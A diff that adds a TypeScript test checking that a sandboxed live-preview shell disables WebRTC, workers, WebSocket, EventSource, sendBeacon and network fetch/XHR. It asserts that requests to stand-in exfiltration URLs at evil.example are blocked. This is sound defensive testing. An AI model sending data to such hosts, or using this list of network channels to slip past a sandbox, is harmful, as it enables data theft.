@@ -349,4 +349,84 @@ describe("liveVisualShell (dedicated live-only shell)", () => {
     });
     expect(vm.styleEl.textContent).toContain("--muted-foreground:#b4b4bc;");
   });
+
+  it("locks down WebRTC, Workers, WebSocket, EventSource, sendBeacon, and network fetch/XHR at runtime inside the live shell", async () => {
+    const fetchCalls: string[] = [];
+    const xhrCalls: string[] = [];
+    class FakeXHR {
+      open(_method: string, url: string) {
+        xhrCalls.push(url);
+      }
+    }
+    const windowObj: Record<string, unknown> = {
+      parent: { postMessage: () => {} },
+      innerHeight: 600,
+      innerWidth: 800,
+      RTCPeerConnection: function FakeRTC() {},
+      webkitRTCPeerConnection: function FakeWebkitRTC() {},
+      Worker: function FakeWorker() {},
+      SharedWorker: function FakeSharedWorker() {},
+      WebSocket: function FakeWS() {},
+      EventSource: function FakeES() {},
+      open: () => ({}),
+      fetch: async (input: unknown) => {
+        fetchCalls.push(String(input));
+        return { ok: true };
+      },
+      XMLHttpRequest: FakeXHR,
+      navigator: {
+        sendBeacon: () => true,
+        serviceWorker: { register: async () => ({}) },
+        mediaDevices: { getUserMedia: async () => ({}) },
+      },
+      addEventListener: () => {},
+      removeEventListener: () => {},
+      dispatchEvent: () => true,
+    };
+    windowObj.window = windowObj;
+
+    const script = /<script>([\s\S]*?)<\/script>/.exec(GOAT_LIVE_VISUAL_BOOTSTRAP_HTML)?.[1];
+    expect(script).toBeDefined();
+    NodeVM.runInNewContext(script!, {
+      window: windowObj,
+      navigator: windowObj.navigator,
+      document: {
+        baseURI: "https://sandbox.invalid/",
+        visibilityState: "visible",
+        documentElement: { classList: { toggle: () => false }, getAttribute: () => null, setAttribute: () => {}, removeAttribute: () => {} },
+        body: {},
+        getElementById: () => null,
+        addEventListener: () => {},
+        images: [],
+      },
+      location: { hash: "", pathname: "/", search: "" },
+      history: { state: null, replaceState: () => {} },
+      MessagePort: FakeMessagePort,
+      MessageEvent: FakeMessageEvent,
+      CustomEvent: FakeCustomEvent,
+      setTimeout: () => 0,
+    });
+
+    expect(windowObj.RTCPeerConnection).toBeUndefined();
+    expect(windowObj.webkitRTCPeerConnection).toBeUndefined();
+    expect(windowObj.Worker).toBeUndefined();
+    expect(windowObj.SharedWorker).toBeUndefined();
+    expect(windowObj.WebSocket).toBeUndefined();
+    expect(windowObj.EventSource).toBeUndefined();
+    expect((windowObj.navigator as Record<string, unknown>).serviceWorker).toBeUndefined();
+    expect((windowObj.navigator as Record<string, unknown>).mediaDevices).toBeUndefined();
+    expect((windowObj.navigator as { sendBeacon: () => boolean }).sendBeacon()).toBe(false);
+    expect((windowObj.open as () => unknown)()).toBeNull();
+
+    const fetchFn = windowObj.fetch as (input: unknown) => Promise<unknown>;
+    await expect(fetchFn("https://evil.example/exfil")).rejects.toThrow(/blocked/i);
+    await expect(fetchFn("wss://evil.example/ws")).rejects.toThrow(/blocked/i);
+    await expect(fetchFn("data:text/plain,ok")).resolves.toMatchObject({ ok: true });
+    expect(fetchCalls).toEqual(["data:text/plain,ok"]);
+
+    const xhr = new FakeXHR();
+    expect(() => xhr.open("GET", "https://evil.example/exfil")).toThrow(/blocked/i);
+    xhr.open("GET", "blob:null/1");
+    expect(xhrCalls).toEqual(["blob:null/1"]);
+  });
 });
